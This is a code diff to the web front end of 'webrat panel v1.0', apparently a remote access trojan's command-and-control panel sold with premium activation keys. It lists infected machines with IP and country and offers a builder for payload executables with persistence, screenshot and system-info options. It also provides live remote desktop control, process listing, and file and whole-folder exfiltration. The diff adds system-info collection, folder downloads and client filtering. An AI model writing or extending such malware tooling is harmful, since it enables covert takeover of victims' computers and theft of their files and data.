@@ -4,6 +4,8 @@ const esc = (s) => String(s).replace(/[&<>"']/g, (c) => ({
   '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
 }[c]));
 
+const HAT = `url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 30'%3E%3Cpath d='M5 25 L22 4 Q26 -2 31 5 L35 15 Z' fill='%23d32f2f'/%3E%3Cpath d='M33 12 q5 2 6 9 q-4 3 -8 0 z' fill='%23d32f2f'/%3E%3Ccircle cx='36' cy='9' r='4.4' fill='%23fff'/%3E%3Crect x='1' y='21' width='34' height='7.5' rx='3.7' fill='%23fff'/%3E%3C/svg%3E")`;
+
 const extra = `
 .row:hover{background:#141414}
 .ua form{display:flex;gap:6px;align-items:center;margin:2px 0}
@@ -12,15 +14,17 @@ td a{color:#e8e8e8;text-decoration:none}
 .sh{background:#0b0b0b;border:1px solid #1e1e1e;border-radius:8px;padding:10px;font:13px/1.5 Rubik,sans-serif;color:#bbb;min-height:180px;white-space:pre-wrap;word-break:break-all;max-height:52vh;overflow:auto}
 .sh-in{display:flex;gap:8px;margin-top:8px}
 .sh-in input{flex:1}
-.shot{width:100%;height:100%;object-fit:contain;display:block;cursor:crosshair}
+.shot{width:100%;height:auto;object-fit:contain;display:block;cursor:crosshair}
+.rd{height:auto;min-height:200px;align-content:center}
 #stage:fullscreen{background:#000;display:flex;align-items:center;justify-content:center}
-#stage:fullscreen .shot{max-height:100vh}
+#stage:fullscreen .shot{max-height:100vh;width:auto}
 .pr-bar{display:flex;gap:8px;margin-bottom:10px;align-items:center}
 .pr-bar .search{flex:1}
 .pr-list{border:1px solid #1e1e1e;border-radius:8px;overflow:auto;max-height:62vh}
-.pr-row{display:flex;gap:10px;align-items:center;padding:5px 8px;font:12px/1.5 ui-monospace,monospace;color:#bbb;border-bottom:1px solid #121212;cursor:default;white-space:nowrap}
+.pr-row{display:flex;gap:9px;align-items:center;padding:5px 8px;font:12px/1.5 ui-monospace,monospace;color:#bbb;border-bottom:1px solid #121212;cursor:default;white-space:nowrap}
 .pr-row:hover{background:#141414}
 .pr-row.sel{background:#191919}
+.pr-ico{width:15px;height:15px;flex:none;object-fit:contain}
 .pr-pid{color:#6f6f6f;min-width:54px;text-align:right}
 .pr-name{color:#e8e8e8;min-width:160px}
 .pr-path{color:#6f6f6f;overflow:hidden;text-overflow:ellipsis}
@@ -33,6 +37,18 @@ td a{color:#e8e8e8;text-decoration:none}
 .sw input:checked+.sw-i::after{left:17px;background:var(--acc)}
 .sw.off,.fld.off,#hook-tg.off{opacity:.4;pointer-events:none}
 .tab-pane[hidden]{display:none}
+.logo{position:relative;padding-left:34px}
+.logo::before,.auth-logo::before,.bar h2::before{content:"";position:absolute;width:22px;height:16px;background:${HAT} no-repeat center/contain;pointer-events:none;transform:rotate(-14deg)}
+.logo::before{left:5px;top:5px}
+.auth-logo,.bar h2{position:relative;display:inline-block}
+.auth-logo::before,.bar h2::before{left:-8px;top:-11px}
+.filters{display:flex;gap:6px;align-items:center;margin-bottom:10px;flex-wrap:wrap}
+.seg{background:#0d0d0d;border:1px solid var(--line2);color:var(--dim);padding:6px 11px;font:500 9px Rubik,sans-serif;letter-spacing:.1em;text-transform:uppercase;cursor:pointer}
+.seg:hover{color:#fff}
+.seg.active{background:var(--fg);border-color:var(--fg);color:#000}
+.filters select{margin-left:auto}
+tbody tr.row{cursor:pointer}
+.flag{width:18px;height:12px;display:block;object-fit:cover}
 `;
 
 const SNOW = `<script>
@@ -130,7 +146,7 @@ function authPage(error) {
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v0.9</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v1.0</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -164,31 +180,73 @@ function paywall() {
 </form></div>`;
 }
 
-function appPage(user, clients) {
+function appPage(user, clients, users) {
   const online = clients.filter((c) => c.status === 'on').length;
 
-  const rows = clients.map((c) => `<tr class="row">
-<td><a href="/app/client/${encodeURIComponent(c.id)}">${esc(c.host)}</a></td>
-<td>${esc(c.os)}</td><td>${esc(c.ip)}</td><td>${esc(c.tag || '—')}</td>
+  const rows = clients.map((c) => `<tr class="row" data-href="/app/client/${encodeURIComponent(c.id)}" data-status="${c.status === 'on' ? 'on' : 'off'}" data-oid="${esc(c.oid)}">
+<td>${esc(c.host)}</td>
+<td>${esc(c.os)}</td>
+<td class="fl">${/^[a-z]{2}$/.test(c.cc) ? `<img class="flag" src="https://flagcdn.com/24x18/${c.cc}.png" alt="${c.cc}">` : '—'}</td>
+<td>${esc(c.ip)}</td><td>${esc(c.tag || '—')}</td>
 <td>${esc(c.owner)}</td>
 <td><span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${c.status === 'on' ? 'online' : 'offline'}</span></td></tr>`).join('');
 
   const body = clients.length
-    ? `<table><thead><tr><th>host</th><th>os</th><th>ip</th><th>тег</th><th>владелец</th><th>статус</th></tr></thead><tbody>${rows}</tbody></table>`
+    ? `<div class="filters">
+<button class="seg active" data-f="all">all</button>
+<button class="seg" data-f="on">online</button>
+<button class="seg" data-f="off">offline</button>
+${user.role === 'admin' ? `<select id="who"><option value="">все пользователи</option>${users.map((u) => `<option value="${esc(u.id)}">${esc(u.login)}</option>`).join('')}</select>` : ''}
+</div>
+<table><thead><tr><th>host</th><th>os</th><th>flag</th><th>ip</th><th>тег</th><th>владелец</th><th>статус</th></tr></thead><tbody>${rows}</tbody></table>`
     : `<div class="empty"><div class="empty-i">0</div><h3>клиентов нет</h3>
 <p>Собери exe в разделе builder и запусти на машине — она появится здесь.</p>
 <a class="btn" href="/app/builder">открыть builder</a></div>`;
 
   return head('клиенты', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'clients')}<main>
-<header class="top"><input class="search" placeholder="поиск по host / ip / тегу">
+<header class="top"><input class="search" id="q" placeholder="поиск по host / ip / тегу">
 <span class="pill"><i class="dot ${online ? 'on' : ''}"></i>${online} online</span></header>
 <div class="content">
 <div class="bar"><h2>userlist / ${clients.length}</h2><button class="btn" onclick="location.reload()">обновить</button></div>
 ${body}</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
-</body></html>`;
+<script>
+const rows = [...document.querySelectorAll('tbody tr.row')];
+const segs = [...document.querySelectorAll('.seg')];
+const who = document.getElementById('who');
+const q = document.getElementById('q');
+let f = 'all';
+
+function apply() {
+  const s = (q.value || '').trim().toLowerCase();
+  const w = who ? who.value : '';
+  for (const r of rows) {
+    const okF = f === 'all' || r.dataset.status === f;
+    const okW = !w || r.dataset.oid === w;
+    const okS = !s || r.textContent.toLowerCase().includes(s);
+    r.hidden = !(okF && okW && okS);
+  }
 }
 
-function builderPage(user, host, tab) {
+for (const b of segs) {
+  b.onclick = () => {
+    f = b.dataset.f;
+    for (const x of segs) x.classList.toggle('active', x === b);
+    apply();
+  };
+}
+if (who) who.onchange = apply;
+if (q) q.oninput = apply;
+
+for (const r of rows) {
+  r.onclick = (e) => {
+    if (e.target.closest('a') || e.target.closest('button')) return;
+    location.href = r.dataset.href;
+  };
+}
+</script></body></html>`;
+}
+
+function builderPage(user, tab) {
   const pane = (key, inner) =>
     `<div class="tab-pane" data-pane="${key}"${tab === key ? '' : ' hidden'}>${inner}</div>`;
 
@@ -214,15 +272,15 @@ function builderPage(user, host, tab) {
     <label class="sw"><input type="checkbox" id="conn" checked><span class="sw-i"></span><span class="sw-l">connect</span></label>
     <label class="sw"><input type="checkbox" id="newconn" checked><span class="sw-i"></span><span class="sw-l">new connect</span></label>
     <label class="sw"><input type="checkbox" id="shot"><span class="sw-i"></span><span class="sw-l">скриншот</span></label>
+    <label class="sw"><input type="checkbox" id="sys"><span class="sw-i"></span><span class="sw-l">system info</span></label>
   </div>
-  <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине, скриншот — снимок экрана картинкой</div>
+  <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине, скриншот — снимок экрана, system info — win, cpu, ram, аптайм</div>
 </div>`;
 
   const build = `<div class="card" style="max-width:520px">
   <h3>сборка</h3>
   <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
   <label class="fld"><span>тег / группа</span><input id="tag" type="text" value="default"></label>
-  <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(host)}"></label>
   <label class="sw" style="margin-top:14px"><input type="checkbox" id="ico"><span class="sw-i"></span><span class="sw-l">своя иконка (.ico)</span></label>
   <input type="file" id="ico-file" accept=".ico" hidden>
   <div class="out" id="ico-name">файл не выбран</div>
@@ -305,8 +363,8 @@ icoFile.onchange = () => {
 };
 
 const KEY = 'webrat.builder';
-const BOOLS = ['admin', 'startup', 'run', 'hook', 'conn', 'newconn', 'shot', 'ico'];
-const TEXTS = ['name', 'tag', 'c2', 'webhook'];
+const BOOLS = ['admin', 'startup', 'run', 'hook', 'conn', 'newconn', 'shot', 'sys', 'ico'];
+const TEXTS = ['name', 'tag', 'webhook'];
 
 function save() {
   try {
@@ -341,7 +399,6 @@ document.getElementById('go').onclick = async () => {
     body: JSON.stringify({
       name: document.getElementById('name').value,
       tag: document.getElementById('tag').value,
-      c2: document.getElementById('c2').value,
       admin: document.getElementById('admin').checked,
       startup: document.getElementById('startup').checked,
       run: document.getElementById('run').checked,
@@ -350,6 +407,7 @@ document.getElementById('go').onclick = async () => {
       conn: document.getElementById('conn').checked,
       newconn: document.getElementById('newconn').checked,
       shot: document.getElementById('shot').checked,
+      sys: document.getElementById('sys').checked,
       icon
     })
   });
@@ -392,62 +450,103 @@ function usersPage(user, list) {
 </div></main></div>${user.snow !== false ? SNOW : ''}</body></html>`;
 }
 
-function settingsPage(user, accent, snow, error, ok) {
-  return head('настройки', accent, snow) + `<body><div class="app">${sidebar(user, 'settings')}<main>
-<header class="top"><span class="pill">аккаунт</span></header>
-<div class="content">
-<div class="bar"><h2>подписка</h2></div>
-<div class="card" style="max-width:420px">
+function settingsPage(user, accent, snow, error, ok, tab) {
+  const pane = (key, inner) =>
+    `<div class="tab-pane" data-pane="${key}"${tab === key ? '' : ' hidden'}>${inner}</div>`;
+
+  const nav = (key, label) =>
+    `<a class="nav-item${tab === key ? ' active' : ''}" href="#${key}" data-tab="${key}">${label}</a>`;
+
+  const sub = `<div class="card" style="max-width:420px">
   <h3>премиум</h3>
   <div class="out">статус: <b>${user.premium ? 'активен' : 'не активирован'}</b></div>
   ${error ? `<div class="err" style="margin-top:10px">${esc(error)}</div>` : ''}
   ${ok ? `<div class="ok" style="margin-top:10px">${esc(ok)}</div>` : ''}
   <form method="post" action="/api/activate" style="margin-top:12px">
+    <input type="hidden" name="tab" value="${tab}">
     <label class="fld"><span>ключ активации</span><input name="key" placeholder="xxxx" autocomplete="off"></label>
     <button class="btn pri wide">активировать</button>
   </form>
-</div>
-<div class="bar" style="margin-top:22px"><h2>оформление</h2></div>
-<div class="card" style="max-width:420px">
+</div>`;
+
+  const design = `<div class="card" style="max-width:420px">
   <h3>акцентный цвет</h3>
   <form method="post" action="/api/accent">
+    <input type="hidden" name="tab" value="${tab}">
     <label class="fld"><span>цвет</span><input type="color" name="color" value="${esc(accent)}"></label>
     <button class="btn pri wide">применить</button>
   </form>
   <h3 style="margin-top:18px">снежинки</h3>
   <div class="out">сейчас: <b>${snow ? 'включены' : 'выключены'}</b></div>
   <form method="post" action="/api/snow" style="margin-top:10px">
+    <input type="hidden" name="tab" value="${tab}">
     <button class="btn wide">${snow ? 'выключить' : 'включить'}</button>
   </form>
-</div>
-<div class="bar" style="margin-top:22px"><h2>пароль</h2></div>
-<div class="card" style="max-width:420px">
+</div>`;
+
+  const pass = `<div class="card" style="max-width:420px">
   <h3>смена пароля</h3>
   <form method="post" action="/api/password">
+    <input type="hidden" name="tab" value="${tab}">
     <label class="fld"><span>текущий пароль</span><input type="password" name="current" required autocomplete="current-password"></label>
     <label class="fld"><span>новый пароль</span><input type="password" name="next" required minlength="4" autocomplete="new-password"></label>
     <button class="btn pri wide">сменить</button>
   </form>
-</div>
-<div class="bar" style="margin-top:22px"><h2>удаление</h2></div>
-<div class="card" style="max-width:420px">
+</div>`;
+
+  const del = `<div class="card" style="max-width:420px">
   <h3>удалить аккаунт</h3>
   <div class="out">клиенты перевесятся на другого админа, аккаунт не восстановить</div>
   <form method="post" action="/api/account/delete" style="margin-top:12px"
         onsubmit="return confirm('Удалить аккаунт?')">
+    <input type="hidden" name="tab" value="${tab}">
     <label class="fld"><span>пароль для подтверждения</span><input type="password" name="password" required autocomplete="current-password"></label>
     <button class="btn wide">удалить аккаунт</button>
   </form>
-</div>
-<div class="bar" style="margin-top:22px"><h2>сессия</h2></div>
-<div class="card" style="max-width:420px">
+</div>`;
+
+  const sess = `<div class="card" style="max-width:420px">
   <h3>${esc(user.login)}</h3>
   <div class="out">роль: <b>${esc(user.role || 'user')}</b></div>
   <form method="post" action="/api/logout" style="margin-top:12px">
     <button class="btn wide">выйти из аккаунта</button>
   </form>
-</div>
-</div></main></div>${snow ? SNOW : ''}</body></html>`;
+</div>`;
+
+  return head('настройки', accent, snow) + `<body><div class="app"><aside><div class="logo">настройки<span>аккаунт</span></div><nav>
+<a class="nav-item back" href="/app"><span class="arrow">←</span>back</a>
+${nav('sub', 'подписка')}
+${nav('design', 'оформление')}
+${nav('pass', 'пароль')}
+${nav('del', 'удаление')}
+${nav('sess', 'сессия')}
+</nav><div class="side-foot">${esc(user.login)}<br>${esc(user.role || 'user')}</div></aside><main>
+<header class="top"><span class="pill">аккаунт</span></header>
+<div class="content">
+${pane('sub', sub)}
+${pane('design', design)}
+${pane('pass', pass)}
+${pane('del', del)}
+${pane('sess', sess)}
+</div></main></div>${snow ? SNOW : ''}
+<script>
+const navItems = [...document.querySelectorAll('.nav-item[data-tab]')];
+const panes = [...document.querySelectorAll('.tab-pane')];
+for (const n of navItems) {
+  n.onclick = (e) => {
+    e.preventDefault();
+    for (const p of panes) p.hidden = p.dataset.pane !== n.dataset.tab;
+    for (const x of navItems) x.classList.toggle('active', x === n);
+    for (const f of document.querySelectorAll('input[name=tab]')) f.value = n.dataset.tab;
+    try { history.replaceState(null, '', '#' + n.dataset.tab); } catch {}
+  };
+}
+const h = location.hash.slice(1);
+if (h) {
+  const t = navItems.find((n) => n.dataset.tab === h);
+  if (t) t.click();
+}
+</script></body></html>`;
 }
 
 const CAT = [
@@ -468,8 +567,7 @@ const CAT = [
 function clientPage(user, c, tab) {
   const rd = `<div class="rd-bar">
 <button class="btn pri" id="play">старт</button>
-<span class="pill" id="fps">0 fps</span>
-<button class="btn" id="full">полный экран</button></div>
+<span class="pill" id="fps">0 fps</span></div>
 <div class="rd" id="stage"><img class="shot" id="scr" alt="" style="display:none">
 <div class="rd-ph" id="ph">нажми «старт»<br><span>${esc(c.os)} · ${esc(c.ip)}</span></div></div>
 <input id="keys" class="search" style="width:100%;margin-top:10px" placeholder="клик по экрану — мышь, правый клик — правый клик, фокус в это поле — клавиатура">`;
@@ -608,11 +706,6 @@ keys.onkeydown = (e) => {
   e.preventDefault();
   if (e.key.length === 1) input({ type: 'text', text: e.key });
   else input({ type: 'key', key: e.key });
-};
-
-document.getElementById('full').onclick = () => {
-  if (document.fullscreenElement) document.exitFullscreen();
-  else document.getElementById('stage').requestFullscreen();
 };
 
 window.addEventListener('beforeunload', () => {
@@ -843,6 +936,10 @@ function draw() {
   for (const p of shown) {
     const row = document.createElement('div');
     row.className = 'pr-row' + (p.own ? ' own' : '');
+    const ic = document.createElement('img');
+    ic.className = 'pr-ico';
+    if (p.icon) ic.src = 'data:image/png;base64,' + p.icon;
+    else ic.style.visibility = 'hidden';
     const pid = document.createElement('span');
     pid.className = 'pr-pid';
     pid.textContent = p.pid;
@@ -853,7 +950,7 @@ function draw() {
     pt.className = 'pr-path';
     pt.textContent = p.path || '—';
     pt.title = p.path || '';
-    row.append(pid, nm, pt);
+    row.append(ic, pid, nm, pt);
     row.onclick = () => {
       if (psel) psel.classList.remove('sel');
       psel = row;
@@ -932,8 +1029,12 @@ function openMenu(x, y, it) {
     menu.appendChild(b);
   };
   if (it) {
-    if (it.dir) add('открыть', () => load(full(it.name)));
-    else add('скачать файл', () => download(it));
+    if (it.dir) {
+      add('открыть', () => load(full(it.name)));
+      add('скачать папку', () => downloadFolder(it));
+    } else {
+      add('скачать файл', () => download(it));
+    }
     add('переименовать', () => rename(it));
     add('копировать путь', () => navigator.clipboard.writeText(full(it.name)).catch(() => {}));
     if (!it.dir) add('свойства', () => alert(it.name + '\\n' + kb(it.size) + '\\n' + new Date(it.mtime).toLocaleString()));
@@ -952,21 +1053,33 @@ function openMenu(x, y, it) {
   menu.style.top = Math.min(y, innerHeight - menu.offsetHeight - 8) + 'px';
 }
 
+function saveBlob(blob, name) {
+  const a = document.createElement('a');
+  const u = URL.createObjectURL(blob);
+  a.href = u;
+  a.download = name;
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  setTimeout(() => URL.revokeObjectURL(u), 5000);
+}
+
 async function download(it) {
   const r = await fetch(api('/file?path=' + encodeURIComponent(full(it.name))));
   if (!r.ok) {
     const j = await r.json().catch(() => ({}));
     return alert(j.error || 'не удалось скачать');
   }
-  const blob = await r.blob();
-  const a = document.createElement('a');
-  const u = URL.createObjectURL(blob);
-  a.href = u;
-  a.download = it.name;
-  document.body.appendChild(a);
-  a.click();
-  a.remove();
-  setTimeout(() => URL.revokeObjectURL(u), 5000);
+  saveBlob(await r.blob(), it.name);
+}
+
+async function downloadFolder(it) {
+  const r = await fetch(api('/folder?path=' + encodeURIComponent(full(it.name))));
+  if (!r.ok) {
+    const j = await r.json().catch(() => ({}));
+    return alert(j.error || 'не удалось скачать папку');
+  }
+  saveBlob(await r.blob(), it.name + '.zip');
 }
 
 async function createFile() {
